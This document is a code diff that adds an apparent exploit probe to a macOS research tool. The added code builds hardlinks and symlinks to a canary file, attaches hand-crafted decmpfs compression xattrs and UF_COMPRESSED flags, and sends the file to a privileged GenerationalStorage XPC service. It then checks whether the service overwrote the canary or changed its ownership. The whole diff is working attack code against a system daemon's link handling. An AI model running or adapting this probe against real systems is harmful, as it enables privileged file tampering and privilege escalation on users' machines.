@@ -2446,6 +2446,72 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                                 unlink(ufDst.fileSystemRepresentation);
                                                 unlink(ufCanary.fileSystemRepresentation);
                                             }
+                                            // v5.0.116: st_nlink=2 + UF_COMPRESSED + valid type-3 decmpfs (raw 0xff & zlib) + symlink dst_XXXXXX + archive dir with UF_COMPRESSED child
+                                            {
+                                                struct { const char *tag; BOOL useZlib; BOOL symDst; } n2uCases[3] = {
+                                                    { "n2uf", NO, NO },
+                                                    { "n2z3", YES, NO },
+                                                    { "n2sym", YES, YES }
+                                                };
+                                                for (int ci = 0; ci < 3; ci++) {
+                                                    NSString *uSrc = [liveStgPfx stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_%s_src.txt", n2uCases[ci].tag]];
+                                                    NSString *uAli = [liveStgPfx stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_%s_ali.txt", n2uCases[ci].tag]];
+                                                    NSString *uDst = [uSrc stringByAppendingString:@"_XXXXXX"];
+                                                    NSString *uCan = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_%s_can_%d.txt", n2uCases[ci].tag, getpid()]];
+                                                    [@"N2UF_DISK_ORIG" writeToFile:uSrc atomically:YES encoding:NSUTF8StringEncoding error:nil];
+                                                    [@"CANARY_N2UF_ORIG" writeToFile:uCan atomically:YES encoding:NSUTF8StringEncoding error:nil];
+                                                    unlink(uAli.fileSystemRepresentation);
+                                                    unlink(uDst.fileSystemRepresentation);
+                                                    int aliRc = link(uSrc.fileSystemRepresentation, uAli.fileSystemRepresentation);
+                                                    int dstRc = n2uCases[ci].symDst
+                                                        ? symlink(uCan.fileSystemRepresentation, uDst.fileSystemRepresentation)
+                                                        : link(uCan.fileSystemRepresentation, uDst.fileSystemRepresentation);
+                                                    int xaRc = -1, chfRc = -1;
+                                                    if (!n2uCases[ci].useZlib) {
+                                                        static const uint8_t decRaw[36] = {
+                                                            'f','p','m','c', 0x03,0x00,0x00,0x00, 0x13,0x00,0x00,0x00, 0x00,0x00,0x00,0x00,
+                                                            0xff,'N','2','U','F','_','D','E','C','M','P','_','V','1','1','6','_','O','K','!'
+                                                        };
+                                                        xaRc = setxattr(uSrc.fileSystemRepresentation, "com.apple.decmpfs", decRaw, sizeof(decRaw), 0, 0);
+                                                    } else {
+                                                        static const uint8_t decZlib[40] = {
+                                                            'f','p','m','c', 0x03,0x00,0x00,0x00, 0x10,0x00,0x00,0x00, 0x00,0x00,0x00,0x00,
+                                                            0x78,0xda,0xf3,0x33,0x8a,0x32,0x8e,0x77,0x71,0x75,0xf6,0x0d,0x88,0xf7,0xf7,0x36,
+                                                            0x34,0x34,0x03,0x00,0x26,0x82,0x04,0x67
+                                                        };
+                                                        xaRc = setxattr(uSrc.fileSystemRepresentation, "com.apple.decmpfs", decZlib, sizeof(decZlib), 0, 0);
+                                                    }
+                                                    chfRc = chflags(uSrc.fileSystemRepresentation, UF_COMPRESSED);
+                                                    __block int uOk = 0; __block NSString *uErr = @"none";
+                                                    int uFd = open(uSrc.fileSystemRepresentation, O_RDONLY);
+                                                    if (uFd >= 0) {
+                                                        NSFileHandle *uFh = [[NSFileHandle alloc] initWithFileDescriptor:uFd closeOnDealloc:YES];
+                                                        dispatch_semaphore_t uSem = dispatch_semaphore_create(0);
+                                                        id pU = [nxOpen remoteObjectProxyWithErrorHandler:^(NSError *err) { uErr = err.localizedDescription ?: @"xpc"; dispatch_semaphore_signal(uSem); }];
+                                                        NSDictionary *uInfo = @{ @"kGSAdditionName": [NSString stringWithFormat:@"kp5_%s_%d", n2uCases[ci].tag, getpid()], @"kGSAdditionNameSpace": @"com.apple.documentversions" };
+                                                        ((void (*)(id, SEL, int64_t, NSFileHandle *, NSDictionary *, void (^)(NSDictionary *, NSData *, NSData *, NSError *)))objc_msgSend)(
+                                                            pU, crAddSel, (int64_t)testRemoteId, uFh, uInfo, ^(NSDictionary *info, NSData *cd1, NSData *cd2, NSError *e) {
+                                                                (void)cd1; (void)cd2;
+                                                                uOk = (info != nil && !e) ? 1 : 0;
+                                                                if (e) uErr = e.localizedDescription ?: @"err";
+                                                                dispatch_semaphore_signal(uSem);
+                                                            });
+                                                        dispatch_semaphore_wait(uSem, dispatch_time(DISPATCH_TIME_NOW, 800 * NSEC_PER_MSEC));
+                                                        [uFh closeFile];
+                                                    }
+                                                    struct stat uSt = {0};
+                                                    stat(uCan.fileSystemRepresentation, &uSt);
+                                                    NSString *uBody = [NSString stringWithContentsOfFile:uCan encoding:NSUTF8StringEncoding error:nil];
+                                                    [cfWriteHits addObject:[NSString stringWithFormat:@"%s=(a=%d,d=%d,xa=%d,cf=%d,ok=%d,e=%@,uid=%d,sz=%lld,nl=%u,b=%@)",
+                                                                            n2uCases[ci].tag, aliRc, dstRc, xaRc, chfRc, uOk, uErr,
+                                                                            (int)uSt.st_uid, (long long)uSt.st_size, (unsigned)uSt.st_nlink, uBody ?: @"nil"]];
+                                                    chflags(uSrc.fileSystemRepresentation, 0);
+                                                    unlink(uSrc.fileSystemRepresentation);
+                                                    unlink(uAli.fileSystemRepresentation);
+                                                    unlink(uDst.fileSystemRepresentation);
+                                                    unlink(uCan.fileSystemRepresentation);
+                                                }
+                                            }
                                             [report appendFormat:@"  GS copyfileWrite(112487): [%@]\n", [cfWriteHits componentsJoinedByString:@" | "]];
 
                                             unlink(aclSrc.fileSystemRepresentation);
